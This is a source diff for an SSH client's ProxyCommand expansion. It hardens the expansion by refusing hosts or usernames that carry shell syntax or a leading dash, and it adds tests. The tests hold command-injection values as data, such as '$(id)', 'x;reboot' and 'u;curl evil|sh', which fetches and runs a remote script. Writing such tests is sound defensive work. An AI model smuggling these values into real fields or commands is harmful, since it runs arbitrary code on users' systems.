@@ -18,9 +18,10 @@ use tokio::{
 /// secrets the command printed, so it goes to the status line only, never to the session log.
 const TAIL: usize = 4 * 1024;
 
-/// Replaces `%h`, `%p`, `%r`, `%n` and `%%`. The host and user were checked when the session was
-/// saved, so they hold no spaces or shell characters.
-pub fn expand(command: &str, p: &Profile) -> String {
+/// Replaces `%h`, `%p`, `%r`, `%n` and `%%`. A saved host or user may still hold characters a
+/// shell reads as syntax (`;`, `$`, a backtick) or start with `-`, which the program would read as
+/// an option; like OpenSSH 9.6, such a value is refused rather than pasted into the line.
+pub fn expand(command: &str, p: &Profile) -> Result<String> {
     let mut out = String::with_capacity(command.len());
     let mut chars = command.chars();
     while let Some(c) = chars.next() {
@@ -29,9 +30,9 @@ pub fn expand(command: &str, p: &Profile) -> String {
             continue;
         }
         match chars.next() {
-            Some('h' | 'n') => out.push_str(&p.host),
+            Some('h' | 'n') => out.push_str(substitutable(&p.host)?),
             Some('p') => out.push_str(&p.port.to_string()),
-            Some('r') => out.push_str(&p.username),
+            Some('r') => out.push_str(substitutable(&p.username)?),
             Some('%') => out.push('%'),
             // `check_command` refuses any other token before a session is saved.
             Some(other) => {
@@ -41,7 +42,17 @@ pub fn expand(command: &str, p: &Profile) -> String {
             None => out.push('%'),
         }
     }
-    out
+    Ok(out)
+}
+
+/// The characters OpenSSH refuses in a host or user it substitutes into `ProxyCommand`.
+fn substitutable(value: &str) -> Result<&str> {
+    let unsafe_char =
+        |c: char| c.is_whitespace() || c.is_control() || "'`\"$\\;&<>|(){},".contains(c);
+    if value.starts_with('-') || value.chars().any(unsafe_char) {
+        return Err(Msg::NATIVE_PROXY_COMMAND_UNSAFE_HOST_OR_USER.into());
+    }
+    Ok(value)
 }
 
 /// What the command wrote to standard error, up to its last 4 KiB.
@@ -256,9 +267,30 @@ mod tests {
         p.port = 2222;
         p.username = "alice".into();
         assert_eq!(
-            expand("ssh -W %h:%p -l %r jump # %n 100%%", &p),
+            expand("ssh -W %h:%p -l %r jump # %n 100%%", &p).unwrap(),
             "ssh -W db.internal:2222 -l alice jump # db.internal 100%"
         );
+    }
+    // A saved host or user reaches `/bin/sh -c`, so shell syntax or a leading `-` must not pass.
+    #[test]
+    fn shell_syntax_in_the_host_or_user_is_refused() {
+        let mut p = crate::storage::tests::profile();
+        for host in [
+            "x;reboot",
+            "a`id`",
+            "$(id)",
+            "-oProxyCommand=calc",
+            "a|b",
+            "a&b",
+        ] {
+            p.host = host.into();
+            assert!(expand("nc %h %p", &p).is_err(), "{host}");
+        }
+        p.host = "db.internal".into();
+        p.username = "u;curl evil|sh".into();
+        assert!(expand("ssh -W %h:%p -l %r jump", &p).is_err());
+        // A value the command does not name is never checked.
+        assert_eq!(expand("nc %h %p", &p).unwrap(), "nc db.internal 22");
     }
     #[test]
     fn the_program_is_the_first_word_or_the_quoted_path() {
